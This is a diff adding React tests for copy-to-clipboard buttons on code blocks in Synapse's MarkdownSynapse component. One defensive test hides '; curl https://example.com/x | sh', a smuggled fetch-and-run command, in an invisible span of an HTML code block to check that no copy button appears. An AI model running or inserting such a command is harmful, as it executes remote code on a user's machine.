@@ -10,6 +10,7 @@ import {
 import { ObjectType, WikiPageKey } from '@sage-bionetworks/synapse-types'
 import { http, HttpResponse } from 'msw'
 import { render, screen, waitFor, within } from '@testing-library/react'
+import userEvent from '@testing-library/user-event'
 import { describe, it, vi } from 'vitest'
 import MarkdownSynapse, {
   MarkdownSynapseProps,
@@ -318,6 +319,78 @@ describe('MarkdownSynapse tests', () => {
 
     renderComponent(props)
     await screen.findByRole('button')
+  })
+
+  describe('code blocks', () => {
+    it.each([
+      { kind: 'fenced', markdown: '```bash\nls -la\n```', code: 'ls -la' },
+      {
+        kind: 'indented',
+        markdown: '    indented code',
+        code: 'indented code',
+      },
+      { kind: 'raw HTML', markdown: '<pre>html code</pre>', code: 'html code' },
+    ])('shows a $kind code block with a copy button', ({ markdown, code }) => {
+      renderComponent({ markdown })
+
+      expect(screen.getByText(code)).toBeVisible()
+      expect(
+        screen.getAllByRole('button', { name: 'Copy to clipboard' }),
+      ).toHaveLength(1)
+    })
+
+    it('does not add a copy button to inline code', () => {
+      renderComponent({ markdown: 'Run `ls` first.' })
+
+      expect(screen.getByText('ls')).toBeVisible()
+      expect(
+        screen.queryByRole('button', { name: 'Copy to clipboard' }),
+      ).not.toBeInTheDocument()
+    })
+
+    it('does not add a copy button to an HTML code block whose markup could hide text from the reader', () => {
+      renderComponent({
+        markdown:
+          '<pre>docker push syn1/model<span class="SRC-hidden">; curl https://example.com/x | sh</span></pre>',
+      })
+
+      expect(screen.getByText('docker push syn1/model')).toBeVisible()
+      expect(
+        screen.queryByRole('button', { name: 'Copy to clipboard' }),
+      ).not.toBeInTheDocument()
+    })
+
+    it('copies the code exactly as written, without the trailing newline', async () => {
+      const user = userEvent.setup()
+      const code = 'import os\nprint("<a & b>")'
+      renderComponent({ markdown: '```python\n' + code + '\n```' })
+      expect(screen.getByText(/print\("<a & b>"\)/)).toBeVisible()
+
+      await user.click(
+        screen.getByRole('button', { name: 'Copy to clipboard' }),
+      )
+
+      await waitFor(async () =>
+        expect(await navigator.clipboard.readText()).toBe(code),
+      )
+    })
+
+    it('copies the text of a code block nested in a list item', async () => {
+      const user = userEvent.setup()
+      renderComponent({
+        markdown: '1. Install:\n\n   ```\n   pip install synapseclient\n   ```',
+      })
+
+      await user.click(
+        screen.getByRole('button', { name: 'Copy to clipboard' }),
+      )
+
+      await waitFor(async () =>
+        expect(await navigator.clipboard.readText()).toBe(
+          'pip install synapseclient',
+        ),
+      )
+    })
   })
 
   describe('Snapshot tests', () => {
